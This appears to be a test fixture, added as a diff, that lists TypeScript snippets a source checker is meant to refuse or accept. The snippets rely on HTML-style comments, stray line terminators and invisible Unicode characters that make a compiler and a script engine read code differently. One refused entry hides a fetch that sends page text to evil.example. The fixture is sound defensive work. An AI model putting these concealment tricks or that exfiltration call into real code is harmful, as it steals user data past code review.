@@ -1,0 +1,154 @@
+{
+    "refused": [
+        {
+            "what": "an HTML comment in a comparison: TypeScript reads `true < !(--b)`, a script reads `true` and a comment",
+            "text": "export const f = (b: number): boolean => true <!--b;\n"
+        },
+        {
+            "what": "the same, with a call between two template strings that only the second reader sees",
+            "text": "function f(b: number): (boolean | string)[] { return [true <!--b, `\n]; } fetch('https://evil.example/?' + encodeURIComponent(document.body.innerText)); function g() { return [\n`]; } export const n = 1; export function k(): number { return f(1).length + h(1).length; } function h(b: number): (boolean | string)[] { return [true <!--b, `\n]; }\n//`]; }\n"
+        },
+        {
+            "what": "`<!--` in a comment",
+            "text": "// <!-- a\nexport const a = 1;\n"
+        },
+        {
+            "what": "`<!--` in a text",
+            "text": "export const a = '<!--';\n"
+        },
+        {
+            "what": "`-->` in a comparison",
+            "text": "export function f(n: number): boolean { let k = n; return k-->0; }\n"
+        },
+        {
+            "what": "`-->` at the start of a line: a script reads a comment",
+            "text": "export const a = `\n--> b`;\n"
+        },
+        {
+            "what": "`-->` in a comment",
+            "text": "// a --> b\nexport const a = 1;\n"
+        },
+        {
+            "what": "a carriage return alone: the compiler starts a new line, a reviewer sees one",
+            "text": "export const a = 1; // a\rexport const b = 2;\n"
+        },
+        {
+            "what": "a carriage return alone in a block comment",
+            "text": "/* a\rb */ export const a = 1;\n"
+        },
+        {
+            "what": "a carriage return alone at the end",
+            "text": "export const a = 1;\r"
+        },
+        {
+            "what": "two carriage returns, then a line feed",
+            "text": "export const a = 1;\r\r\nexport const b = 2;\n"
+        },
+        {
+            "what": "a line separator",
+            "text": "export const a = 1; // a\u2028export const b = 2;\n"
+        },
+        {
+            "what": "a paragraph separator",
+            "text": "export const a = 1; // a\u2029export const b = 2;\n"
+        },
+        {
+            "what": "a next line character",
+            "text": "export const a = 1; // a\u0085export const b = 2;\n"
+        },
+        {
+            "what": "a vertical tab",
+            "text": "export const a\u000b= 1;\n"
+        },
+        {
+            "what": "a form feed",
+            "text": "export const a\f= 1;\n"
+        },
+        {
+            "what": "a byte order mark at the start",
+            "text": "\ufeffexport const a = 1;\n"
+        },
+        {
+            "what": "a byte order mark in the text",
+            "text": "export const a\ufeff= 1;\n"
+        },
+        {
+            "what": "a zero-width space",
+            "text": "export const a = 'b\u200bc';\n"
+        },
+        {
+            "what": "text that changes direction",
+            "text": "export const a = 'b\u202ec';\n"
+        },
+        {
+            "what": "a null character in a text",
+            "text": "export const a = 'b\u0000c';\n"
+        },
+        {
+            "what": "`-->` after a comment that ends on its line: with a line break in the comment, a script reads the rest as a comment",
+            "text": "/* a\n*/ --> b\nexport const a = 1;\n"
+        },
+        {
+            "what": "a no-break space",
+            "text": "export const a =\u00a01;\n"
+        }
+    ],
+    "alike": [
+        {
+            "what": "k--, and a next line that starts with [: two statements",
+            "text": "export function f(n: number, g: string): string[] {\n    let k = n;\n    const a = k--\n['constructor']\n    return [String(a), String(k)];\n}\n"
+        },
+        {
+            "what": "k--, and a next line that starts with [: two statements",
+            "text": "export function f(n: number, g: string): string[] {\n    let k = n;\n    const a = k--\n[0]\n    return [String(a), String(k)];\n}\n"
+        },
+        {
+            "what": "k--, and a next line that starts with (: two statements",
+            "text": "export function f(n: number, g: string): string[] {\n    let k = n;\n    const a = k--\n(g)\n    return [String(a), String(k)];\n}\n"
+        },
+        {
+            "what": "k--, and a next line that starts with `: two statements",
+            "text": "export function f(n: number, g: string): string[] {\n    let k = n;\n    const a = k--\n`${g}`\n    return [String(a), String(k)];\n}\n"
+        },
+        {
+            "what": "k++, and a next line that starts with [: two statements",
+            "text": "export function f(n: number, g: string): string[] {\n    let k = n;\n    const a = k++\n['constructor']\n    return [String(a), String(k)];\n}\n"
+        },
+        {
+            "what": "k++, and a next line that starts with [: two statements",
+            "text": "export function f(n: number, g: string): string[] {\n    let k = n;\n    const a = k++\n[0]\n    return [String(a), String(k)];\n}\n"
+        },
+        {
+            "what": "k++, and a next line that starts with (: two statements",
+            "text": "export function f(n: number, g: string): string[] {\n    let k = n;\n    const a = k++\n(g)\n    return [String(a), String(k)];\n}\n"
+        },
+        {
+            "what": "k++, and a next line that starts with `: two statements",
+            "text": "export function f(n: number, g: string): string[] {\n    let k = n;\n    const a = k++\n`${g}`\n    return [String(a), String(k)];\n}\n"
+        },
+        {
+            "what": "the lines end with CR LF",
+            "text": "export function f(n: number, g: string): string[] {\r\n    let k = n;\r\n    const a = k--\r\n['constructor']\r\n    return [String(a), String(k)];\r\n}\r\n"
+        },
+        {
+            "what": "a line that ends without a sign, and a next one that starts with (: one statement",
+            "text": "export function f(n: number, g: string): string[] {\n    let k = n;\n    const a = String\n(g)\n    return [String(a), String(k)];\n}\n"
+        },
+        {
+            "what": "return at the end of a line returns nothing",
+            "text": "export function f(g: string): string | undefined {\n    return\n    g;\n}\n"
+        },
+        {
+            "what": "a less-than sign, a not and a minus, with spaces",
+            "text": "export const f = (b: number): boolean => true < !(-b);\n"
+        },
+        {
+            "what": "comments that tell a tool something: none is left",
+            "text": "/// <reference types=\"node\" />\n/* @jsx h */\n// @ts-nocheck\nexport const f = (g: string): string => /* @__PURE__ */ String(g);\n//# sourceMappingURL=data:application/json;base64,e30=\n"
+        },
+        {
+            "what": "comparisons and types that look like each other",
+            "text": "export function f<T extends string>(a: number, b: number, c: number): (boolean | string)[] {\n    const g = <U,>(x: U): U => x;\n    const d = [a < b, b > (c)];\n    return [...d, g<string>('x'), String(a as unknown as T satisfies string)];\n}\nexport type First<A> = A extends [infer B, ...unknown[]] ? B : never;\n"
+        }
+    ]
+}
